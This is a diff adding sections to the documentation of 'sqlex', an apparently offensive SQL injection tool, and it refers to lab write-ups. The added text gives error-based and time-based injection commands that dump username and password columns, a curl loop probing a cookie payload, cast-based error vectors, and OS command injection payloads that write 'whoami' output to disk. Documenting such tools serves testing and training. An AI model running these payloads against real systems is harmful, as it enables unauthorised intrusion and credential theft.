@@ -141,6 +141,66 @@ sqlex -u "http://target/item?id=1" -t E
 sqlex -u "http://target/item?id=1" -t BE   # try error first, fall back to boolean
 ```
 
+### Error-based against a target that truncates its query
+
+Some applications cap the statement they build. The symptom is a parse error that names a
+character position and prints a statement cut mid-expression:
+
+```
+Unterminated string literal started at position 95 in SQL SELECT * FROM tracking WHERE id =
+'' AND 1=CAST((SELECT 1) AS int)                            -'. Expected  char
+```
+
+Nothing is wrong with the payload — it was chopped in half before the DBMS saw it. Left
+alone, sqlex sends its whole payload set, every one of them comes back as the same parse
+error, and the run ends in `not injectable`, which is a fact about the payload length and
+not about the target.
+
+**Measure the budget** by padding a payload that works with spaces before its comment,
+until it stops working:
+
+```sh
+B="https://target"
+core="' AND 1=CAST((SELECT 1) AS int)"
+for n in 55 60 61 65 70; do
+  pad=$(( n - ${#core} - 2 ))
+  P="$core$(printf ' %.0s' $(seq 1 $pad))--"
+  printf 'total=%s -> ' "${#P}"
+  curl -sk "$B/" -H "Cookie: TrackingId=$P" | grep -q 'Unterminated' && echo TRUNCATED || echo ok
+done
+```
+
+**Give the payload the whole budget.** Whatever already sits in the injected parameter is
+spent from the same allowance, so empty it — `--cookie "TrackingId="` rather than
+`--cookie "TrackingId=<the real value>"`. On this shape of target that is worth 16-32
+characters, which is the difference between fitting and not.
+
+**Then cap the payloads:**
+
+```sh
+sqlex -u "https://target/" --cookie "TrackingId=" -t E -b \
+      --max-payload-len 60 --banner --current-user --current-db
+```
+
+`--max-payload-len` skips anything over the cap instead of sending it, and sqlex picks the
+compact per-DBMS vectors — on PostgreSQL, `AND 1=[INFERENCE]::INT`, which leaks a value by
+failing to cast it and costs 10 characters of overhead instead of ~120.
+
+Extraction obeys the same cap, and says so when a query cannot fit:
+
+```
+error-based extraction failed (2 payload(s) skipped: longer than --max-payload-len 60)
+```
+
+That message means the *question* was too long, not that the target refused it — shorten it
+(`-C password` alone rather than `-C 'username,password'`, an unqualified table name, a
+narrower row range) and run again.
+
+The cap applies to the query the application builds. The error message it prints back is a
+separate budget — a 60-character query happily returns a 120-character banner.
+
+Worked end to end in [LAB-26](../lab-writeup/writeups/LAB-26.md).
+
 ### Time-based blind
 
 When the page is completely static regardless of query result.
@@ -154,6 +214,58 @@ sqlex -u "http://target/item?id=1" -t T --time-sec 8 --timeout 15
 # Confirm detection against flaky networks
 sqlex -u "http://target/item?id=1" -t T --retries 5
 ```
+
+### Time-based extraction: making a stopwatch trustworthy
+
+A time channel is the only one where the tool can be *wrong* rather than merely slow, so
+three things are worth knowing before a long run.
+
+**One thread. Always.** Many applications serialise sleeping queries: while one request
+sits inside `PG_SLEEP`, the next one queues behind it and inherits the wait. Every timing
+in an overlapping batch is then inflated — and inflated timings read as "true", so the
+inference does not error out, it produces wrong data. sqlex warns when an enumeration
+starts on a time vector with `--threads > 1`; take the warning literally.
+
+```sh
+sqlex -u "https://target/" --cookie "TrackingId=…" -t T -b --threads 1 --time-sec 2 \
+      -D public -T users -C username,password --dump
+```
+
+**Size the sleep against the measured noise, not against a rule of thumb.** The
+`[SUCCESS]` block prints the baseline it modelled:
+
+```
+Evidence : baseline mean=0.60s stddev=0.01s max=0.61s threshold=4.36s; sleep(0) avg 0.55s,
+           sleep(5) avg 5.56s, sleep(10) 10.61s — delay scales with the injected value
+```
+
+A 0.6 s mean with 0.01 s of jitter leaves room for `--time-sec 2`, and halving the sleep
+roughly halves the wall time of the whole dump. A target with a 1.4 s mean and 0.5 s of
+jitter does not — leave it at 5, or raise it. Read the numbers off detection, then choose.
+
+**Every character is confirmed.** A binary search cannot detect its own mistake: one
+contaminated comparison moves the walk into the wrong half and every later comparison stays
+consistent with it, so the output is a plausible character, not an error. On a time vector
+sqlex therefore re-asks each character directly — "is position *n* equal to *c*?" — and
+accepts it only if that probe delays too. Unconfirmable characters are still returned, but
+named:
+
+```
+[WARNING] character 5 ('t') could not be confirmed after 3 searches; the value may be wrong
+```
+
+That costs one extra request per character, and only on `-t T`; boolean and error
+extraction are untouched.
+
+**A slow run narrates itself.** Time-based extraction prints the value as it arrives, so a
+30-minute dump is distinguishable from a hung process:
+
+```
+[INFO] dump_public_users_password_0: kt9b0kfbuk9eu2 (14/20)
+```
+
+Worked end to end in [LAB-27](../lab-writeup/writeups/LAB-27.md) (detection only) and
+[LAB-28](../lab-writeup/writeups/LAB-28.md) (full credential dump).
 
 ### Force DBMS
 
@@ -230,6 +342,17 @@ sqlex -u "http://target/item?id=1" -D shopdb -T users \
 sqlex -u "http://target/item?id=1" -D shopdb -T orders \
       --dump --start 51 --stop 100
 ```
+
+`-D` is optional. Left out, sqlex reads the database the connection is already on and
+says which one it picked, the way an unqualified table name resolves in any client:
+
+```
+[INFO] no -D given, using current database 'public'
+[INFO] table 'public.users' has 3 entries
+```
+
+Pass `-D` when the data you want lives in another database on the same server, or when
+you want the run pinned to a name rather than to whatever the app happens to connect as.
 
 ### Column count for a UNION attack
 
@@ -578,6 +701,39 @@ platform prerequisites are printed with the finding.
 With `--oast-domain`, sqlex cannot poll for you: it delivers the payloads and
 tells you to check your collaborator.
 
+### Reading a silent OOB run
+
+Silence on an OOB run has three very different causes, and the run tells you which
+one you are looking at before it tests anything:
+
+```
+[INFO] OOB domain: ihjq1134en8860ykctidogf8zhajmv60g.oast.pro
+[INFO] OOB channel verified: a lookup from this host reached the collaborator
+```
+
+That line is a self-test — sqlex resolves a unique subdomain of its own domain and
+waits for that lookup to come back through the poll API. It costs one DNS query, and
+it is what makes a later silence meaningful:
+
+| What you see | What it means |
+| --- | --- |
+| `channel verified` then `no payload-labelled callback` | A real negative: the target made no outbound request for any vector tried. |
+| `channel self-test produced no callback` | Inconclusive. The collaborator is unreachable or filtered from *your* network; the target was never given a fair test. |
+| `N unrelated lookup(s) of the collaborator domain` | Callbacks arrived but none carried a label sqlex sent, so none of them came from a payload. `-v 2` lists them. |
+
+That last line is the normal state of a shared collaborator domain, not a hint: public
+resolvers probe these domains constantly, service lookups such as `_.<domain>` show up on
+their own, and the run's own channel self-test is filtered out before the count. Only a
+callback carrying one of the run's payload labels is treated as a finding.
+
+Some environments will not let you use the public servers at all. Lab and CTF targets in
+particular are often allowed to reach only one blessed collaborator domain — see
+[LAB-30](../lab-writeup/writeups/LAB-30.md), where every payload delivers, the channel
+self-test passes, and the target still never calls out — to three independent collaborator
+services, across every vector and both DNS-only and HTTP shapes. In that situation
+`--oast-domain <your-collaborator>` is the flag: sqlex sends the payloads and you watch the
+callbacks yourself.
+
 > OOB proves execution but does not extract data on its own — run `-t B`, `E`
 > or `T` for enumeration.
 
@@ -673,6 +829,29 @@ as vulnerable:
 stddev=1.70s max=5.89s threshold=9.15s); raise --time-sec above 10s or use
 another technique
 ```
+
+### What a clean result does and does not mean
+
+`no injectable parameters found` means *no SQL injection was found in the parameters
+tested*. It is not a statement about the endpoint's security, and it is not a statement
+about any other bug class — sqlex has no OS command injection, SSTI, XXE or deserialisation
+technique, so an endpoint vulnerable to one of those is silent to it by construction.
+
+[LAB-29](../lab-writeup/writeups/LAB-29.md) is the worked case: a feedback form that pastes
+the `email` field straight into a shell command. `x||sleep 5||` delays the response by 5.6
+seconds and `x||whoami>/var/www/images/out.txt||` writes the answer to disk — while sqlex
+runs 483 requests against the same parameter and correctly reports nothing, because there is
+no SQL there to find.
+
+That endpoint also shows why the finding rules are strict rather than convenient. A quoted
+payload makes the *shell* command fail, so the application answers `500` with a short error
+body — the exact shape a "500 on a quoted payload means error-based SQLi" heuristic reports
+as a confirmed finding. sqlex requires a known DBMS error pattern or its marker in
+delimited form before it calls an error a finding, so it stays quiet.
+
+Before writing an endpoint off, check what was actually tested: the `[INFO] testing …` lines
+name each parameter, and `--test-parameter`, `--level`, `-r` (a full request from Burp) and
+`--technique` all change the surface that was covered.
 
 ---
 
@@ -1034,6 +1213,7 @@ you have closed the terminal.
 | `--not-string` | | False-response string anchor |
 | `--code` | | True-response HTTP code |
 | `--text-only` | | Text-only comparison |
+| `--max-payload-len` | `0` | Skip payloads over N characters (target truncates its query); `0` = no cap |
 
 ### Request
 
@@ -1078,7 +1258,7 @@ you have closed the terminal.
 | `--columns` | | Columns in `--db`/`--table` |
 | `--dump` | | Dump rows |
 | `--count` | | Row count only |
-| `--db` | `-D` | Target database |
+| `--db` | `-D` | Target database (default: the current database) |
 | `--table` | `-T` | Target table |
 | `--col` | `-C` | Columns (comma-sep) |
 | `--start` | | First row (1-based) |
@@ -1109,7 +1289,7 @@ you have closed the terminal.
 | `--oast-server` | Self-hosted interactsh server |
 | `--oast-token` | interactsh authorization token |
 | `--oast-domain` | Static collaborator domain (manual correlation) |
-| `--oast-timeout` | Seconds to wait for a callback (default 25) |
+| `--oast-timeout` | Seconds to wait for a callback (default 25; the startup channel self-test is capped at 12s) |
 
 ### Second-Order
 
@@ -1131,6 +1311,9 @@ you have closed the terminal.
 | --- | --- | --- |
 | `--batch` | `-b` | Non-interactive |
 | `--verbose` | `-v` | 0–6 |
+| `--version` | | Print the version and exit |
+| `--list-tampers` | | List tamper scripts and exit |
+| `--help` | `-h` | Full flag reference |
 
 ### Exit codes
 
